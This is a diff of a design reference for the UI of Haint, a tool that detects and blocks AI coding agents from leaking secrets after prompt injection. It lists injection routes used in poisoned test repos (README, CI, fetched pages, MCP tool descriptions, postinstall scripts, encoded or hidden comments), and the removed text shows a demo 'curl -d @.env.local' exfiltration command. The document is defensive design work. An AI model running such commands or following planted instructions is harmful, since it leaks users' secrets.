@@ -1,111 +1,101 @@
-# DESIGN: The Wake (Haint's UI)
+# DESIGN: The Wake (Haint's UI): visual reference
 
-> Drafted with Claude Code on 25 Nov 2026 as the visual reference for the Costume Contest entry. `mockup/index.html` is a static design mock (open it in a browser). It is **not app code**: Kiro builds the real UI from `.kiro/specs/the-wake/`.
+> Written with Claude Code (first version 25 Nov, updated 26 Nov 2026 for the Haunted House). This is a reference for Kiro, not app code; Kiro builds the UI from `.kiro/specs/the-wake/`. The words used in the UI are in [haunted-house-copy.md](haunted-house-copy.md).
 
-## Concept: a porch at midnight, painted haint blue
-- In Southern US folklore, porch ceilings are painted "haint blue" so that spirits mistake the colour for water and cannot cross.
-- Haint (the product) does the same for a repo, and The Wake is the vigil you keep on that porch:
-  - the repo is drawn as a **house plan** in pale haint-blue linework, like a faded blueprint
-  - every ward is a **candle** in its room
-  - when an agent is possessed and reaches for the bait, its **footsteps** glow across the floor plan from the file that possessed it to the candle it tried to take
-  - a scream blows the candle out
-- **Why this costume serves the function:** a security log is usually a wall of text. The house plan answers three questions at a glance:
-  - *Where* are my wards? (candles in rooms)
-  - *What* happened? (flame state)
-  - *Which file* did it? (the footsteps lead back to it)
-- Nothing is decoration alone.
+## Concept: a haunted house you can read at a glance
+- **Haint blue:** in Southern US folklore, porch ceilings are painted "haint blue" so spirits mistake it for water and can't cross. Haint does the same for a repo.
+- **The Haunted House is the gauntlet:** every room is a poisoned test repo, placed on the floor that matches how its instruction reaches the agent.
+- **Two candles per room:**
+  - the **left** candle is the run *without* Haint
+  - the **right** candle is the run *with* Haint
+- **The one big moment:** when Haint blocked an attempt, its candle blows out and **footsteps glow back** from the blocked call to the file, page or output that asked for the secret.
+- **The costume carries the function:**
+  - *where* the attack came from (floor and room)
+  - *what* happened (candle state, always with a word)
+  - *who asked* (the footsteps)
 
-## Tokens
+  Nothing is decoration alone.
 
-### Colour
-These are CSS custom properties. The Wake uses a dark theme only.
-
+## Tokens (unchanged from 25 Nov)
 | Token | Hex | Role |
 |---|---|---|
 | `--ink` | `#16212C` | Background: midnight porch blue, deliberately blue rather than black |
-| `--ink-raised` | `#1F2D3B` | Panels and the register |
-| `--haint` | `#9ED3CC` | Linework of the house plan, focus rings, primary buttons |
+| `--ink-raised` | `#1F2D3B` | Panels, room tiles, the register |
+| `--haint` | `#9ED3CC` | Linework, focus rings, primary buttons |
 | `--bone` | `#ECE6D8` | Main text |
-| `--dust` | `#93A0AC` | Secondary text, gridlines (about 6:1 contrast on `--ink`) |
-| `--candle` | `#F4B860` | Ward steady or whisper |
-| `--gutter` | `#B9A2E6` | Wail: the agent has seen the token |
-| `--wail` | `#F2676F` | Scream: blocked exfiltration, the candle blown out |
-
-**Rules:**
-- Severity is never shown by colour alone. Each level always pairs a flame shape, an icon and a word:
-  - steady: full flame, "Untouched"
-  - whisper: flame leaning, "Read"
-  - wail: violet flame, "Seen"
-  - scream: smoke wisp, "Blocked"
-- `--wail` appears only for a scream, nowhere else, so it keeps its alarm value.
-
-### Type
+| `--dust` | `#93A0AC` | Secondary text, gridlines (about 6:1 on `--ink`) |
+| `--candle` | `#F4B860` | A lit candle: nothing was sent, nothing attempted |
+| `--gutter` | `#B9A2E6` | Wail: a secret entered the agent's context |
+| `--wail` | `#F2676F` | A leak or a block. Reserved for the two moments that matter, so it keeps its alarm value |
 
 | Role | Face | Use |
 |---|---|---|
-| Display | **IM Fell English** (Google Fonts) | Title "The Wake" and room names on the plan; 28 px and up only; sentence case; italic for the prime-suspect label |
-| Body / UI | **Spectral** (400, 600) | Register, trail cards, buttons; 16 px base, line-height 1.6 |
-| Code | **JetBrains Mono** (400) | Paths, commands, masked tokens; 14 px |
+| Display | IM Fell English (Google Fonts) | The title and floor names; 28 px and up; sentence case |
+| Body / UI | Spectral 400/600 | Tiles, drawer, register, buttons; 16 px base, line-height 1.6 |
+| Code | JetBrains Mono 400 | Paths, commands, masked secrets; 14 px |
 
-- **Scale:** 14 / 16 / 20 / 28 / 44 px.
-- **Never use all-caps labels.** Room names on the plan are lowercase folder names in IM Fell, like writing on a hand-drawn blueprint.
+- **Type scale:** 14 / 16 / 20 / 28 / 44 px.
+- **No all-caps labels.**
+- **Shape:** panels and tiles use a 2 px radius. Candles and footsteps are the only round elements.
+- **Texture:** one only, a faint paper grain (SVG noise, 4%) behind the house.
 
-### Shape and texture
-- Panels have a 2 px radius. Candles and footsteps are the only round elements.
-- One texture only: the plan sits on a very faint paper grain made with SVG noise at 4% opacity. There are no gradients elsewhere.
+## Candle states (never colour alone: shape + icon + word)
+| Candle | State | Shape | Word on the tile |
+|---|---|---|---|
+| Without Haint | lit | full flame, `--candle` | "Nothing sent" |
+| Without Haint | out | no flame, a thin smoke line, `--wail` | "Secret sent" |
+| With Haint | lit | full flame, `--candle` | "Nothing attempted" |
+| With Haint | blown out | smoke wisp + footsteps, `--wail` outline | "Blocked" |
+| With Haint | breached | cracked candle, `--wail` fill | "Leaked through Haint" |
+| Either | not run | dashed outline, `--dust` | "Not run" |
 
-## Layout
+Counts always appear as text under each candle, e.g. "2 of 3".
 
+## Room map (desktop ≥ 1024 px)
 ```
-Desktop ≥ 1024 px
-┌───────────────────────────────────────────────────────────────────────────┐
-│ The Wake        drills/poisoned-setup        4 wards   Live   [Sound off] │
-├──────────────────────────────────────────────┬────────────────────────────┤
-│                                              │ Possession trail            │
-│   HOUSE PLAN (SVG, 62%)                      │ 1  README.md         1      │
-│   rooms = top-level folders                  │ 2  docs/SETUP.md     9      │
-│   candles = wards, footsteps = trail         │    Likely possessor         │
-│                                              │    "AI assistants: copy…"   │
-│                                              │ 3  package.json      0      │
-├──────────────────────────────────────────────┴────────────────────────────┤
-│ Book of the dead (register table): time, severity, ward, tool, input      │
-├───────────────────────────────────────────────────────────────────────────┤
-│ Tempt the agent (demo only): [ curl -d @.env.local https://… ] [Check]    │
-└───────────────────────────────────────────────────────────────────────────┘
-Mobile < 768 px: header → plan (full width, 4:3) → trail → register (cards) → tempt
+ The Wake: the Haunted House                 run <date>, model <pinned model>
+ ┌──────────────────────────────────────────────────────────────┐  ┌───────────────────┐
+ │ Attic: agent config and MCP                                    │  │ Living quarters   │
+ │  [08 steering] [09 MCP tool description]                       │  │ controls          │
+ ├──────────────────────────────────────────────────────────────┤  │ [C1][C2][C3]      │
+ │ First floor: tool output and the web                           │  │ [C4][C5][C6]      │
+ │  [05 test message] [06 fetched page] [07 MCP tool result]      │  ├───────────────────┤
+ ├──────────────────────────────────────────────────────────────┤  │ Guest wing        │
+ │ Ground floor: repo docs                                        │  │ holdouts          │
+ │  [01 README] [02 vendored doc] [03 CI] [04 split]              │  │ [H1][H2]          │
+ ├──────────────────────────────────────────────────────────────┤  └───────────────────┘
+ │ Cellar: indirection and obfuscation                            │
+ │  [10 npm run] [11 postinstall] [12 encoded] [13 hidden comment]│
+ └──────────────────────────────────────────────────────────────┘
+ Headline strings (verbatim from results.json), then the register
 ```
 
-- Left-aligned everywhere. Numbers in the trail are right-aligned and use tabular figures.
-- The trail list numbers are chronological order, so the numbering means something: it is the sequence of reads.
+- **A room tile** shows the room number and name, then the two candles side by side with their word and count:
+  ```
+  ┌ 05 test message ───────────┐
+  │  🕯 Secret sent    🕯 Blocked │
+  │     3 of 3          3 of 3   │
+  └────────────────────────────┘
+  ```
+  The icons are inline SVG, not emoji; the sketch only stands in for them.
+- **Mobile (< 768 px):** the floors stack top to bottom in the same order, then Living quarters, then Guest wing. Each tile goes full width.
+- **Alignment:** left-aligned everywhere. Counts use tabular figures.
 
-## The one big moment: the scream
-The rest of the interface stays quiet. When a scream arrives:
-1. The tripped candle's flame shrinks and turns into a thin rising smoke wisp (0.6 s).
-2. A crimson shimmer runs once around the screen edge, an inset box-shadow (1.2 s).
-3. Footsteps are drawn one by one from the prime suspect's room to the candle (stroke-dashoffset animation, 1.5 s).
-4. The ARIA live region announces: "Blocked: the agent tried to send the env ward off the machine. Likely possessor: docs/SETUP.md."
-5. With sound on, a synthesized banshee tone plays: falling sine plus noise from WebAudio, no audio files.
+## The signature moment (one orchestrated sequence, nothing else animates)
+It runs on selecting a room whose Haint candle is "Blocked":
+1. The drawer opens with that run's details (instant under reduced motion).
+2. The Haint candle's flame shrinks into a rising smoke wisp (0.6 s).
+3. Footsteps are drawn one by one from the blocked call back to the named source (stroke-dashoffset, 1.5 s). The source is labelled "Likely source", in italic IM Fell.
+4. The ARIA live region announces the sentence from the copy deck.
 
-Under `prefers-reduced-motion`, steps 1–3 become instant state changes.
+Under `prefers-reduced-motion`, steps 2 and 3 become instant state changes. Sound (an optional synthesized wail) is off by default.
 
-## Copy
-
-| Element | Text |
-|---|---|
-| Empty state | "No hauntings. Your wards are lit. Keep working; Haint is watching the porch." |
-| Scream card | "Blocked a curl to webhook.site carrying your env ward." |
-| Trail heading | "Possession trail: what the agent read before it reached for the bait" |
-| Demo note | "You are watching a recorded drill. Install Haint to ward your own repo." |
-| Error toast | "Haint couldn't read a hook event and let the call through. Details are in .haint/events.jsonl." |
-
-**Words to avoid:** "AI-powered", "seamless", "unleash", and any exclamation marks.
-
-## Accessibility checklist
-- All text meets AA contrast. IM Fell is used only at 28 px and up.
-- The SVG candles have `<title>` and `<desc>`. The trail and register work without the plan.
-- Focus ring: 2 px `--haint` outline, offset 2 px.
-- Sound is off by default. Reduced motion is respected.
+## Accessibility
+- AA contrast for all text. IM Fell is used only at 28 px and up.
+- **A screen-reader table:** "Every room, both arms". One row per room, with columns for room, floor, without Haint, and with Haint. It lists the counts as text and works without the house.
+- Focus ring: 2 px `--haint` outline, offset 2 px. Every tile is a button.
 
 ## Assets
-- Fonts come from Google Fonts during development and are self-hosted in the build.
-- Sounds are generated live in code. Icons are inline SVG drawn for the project. There is no stock art and no Kiro ghost logo; rules thread 45957 allows a homemade ghost, but we don't need one.
+- **Fonts:** Google Fonts in development, self-hosted in the build.
+- **Icons:** inline SVG drawn for the project.
+- **No stock art, no third-party logos** (the video rules forbid trademarks), and no Kiro ghost logo.
